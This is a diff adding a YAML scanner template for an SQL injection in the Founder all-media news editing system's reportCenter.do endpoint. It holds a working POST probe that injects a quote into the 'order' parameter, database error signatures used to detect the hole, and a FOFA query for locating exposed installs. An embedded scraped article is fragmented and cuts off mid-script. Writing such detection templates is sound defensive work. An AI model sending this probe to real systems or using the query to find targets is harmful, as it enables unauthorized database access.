@@ -1,0 +1,204 @@
+Id:
+VulnIde: 'vuln-Tss-1420-2'
+Name: '【漏洞复现】方正畅享全媒体新闻采编系统reportCenter.do存在sql注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/newsedit/report/reportCenter.do'
+    PostData: |-
+      type=paperLayoutList&paperDate=2024-10-1&token=1&pageNo=1&pageSize=1&order=x'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】【漏洞复现】方正畅享全媒体新闻采编系统reportCenter.do存在sql注入漏洞
+
+
+
+
+
+  PokerSec
+
+
+
+
+
+
+
+  PokerSec 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  先关注，不迷路，成为你渗透大师路上的王牌.
+
+  人和人交往还是少说话，克制表达欲，平静温和就行，不自卑也别炫耀，别为了获得共鸣，讲起过往没完没了，仔细想想，你哪次滔滔不绝后，带来的不是悔恨！ ——《我们生活在巨大的差距里》
+
+  免责声明
+
+  请勿利用文章内的相关技术从事非法测试，由于传播、利用此文所提供的信息或者工具而造成的任何直接或者间接的后果及损失，均由使用者本人负责，所产生的一切不良后果与文章作者无关。该文章仅供学习用途使用。
+
+  漏洞介绍
+
+  北京北大方正电子有限公司是跨媒体信息传播领域技术、产品和服务的领先提供商。北京北大方正电子有限公司方正畅享全媒体新闻采编系统存在sql注入漏洞，攻击者可利用该漏洞获取数据库敏感信息。
+
+  fofa
+
+
+
+  web.body="/newsedit/newsedit/" || app="FOUNDER-全媒体采编系统"
+
+  漏洞复现
+
+  POC:
+
+  (这微信页面直接复制代码格式会乱，可以浏览器打开复制)
+
+  POST /newsedit/report/reportCenter.
+
+  do
+
+  HTTP/1.1
+
+  Host: 
+
+  Content-Type: application/x-www-form-urlencoded
+
+  type
+
+  =paperLayoutList&paperDate=2024-10-1&token=1&pageNo=1&pageSize=1&order=x
+
+  '
+
+  nuclei脚本
+
+  id
+
+  : fangzheng-xinwencaibian-reportCenter-sqli
+
+  info:
+
+  name: fangzheng-xinwencaibian-reportCenter-sqli
+
+  author: PokerSec
+
+  severity: high
+
+  metadata:
+
+  fofasearch: app=
+
+  "FOUNDER-全媒体采编系统"
+
+  http:
+
+  - raw:
+
+  - |
+
+  POST /newsedit/report/reportCenter.
+
+  do
+
+  HTTP/1.1
+
+  Host: {{Hostname}}
+
+  Content-Type: application/x-www-form-urlencoded
+
+
+
+  type
+
+  =paperLayoutList&paperDate=2024-10-1&token=1&pag
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-65929）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://www.founder.com.cn/'
+PocType: yaml
+PocNum: 1
+Hash: ""
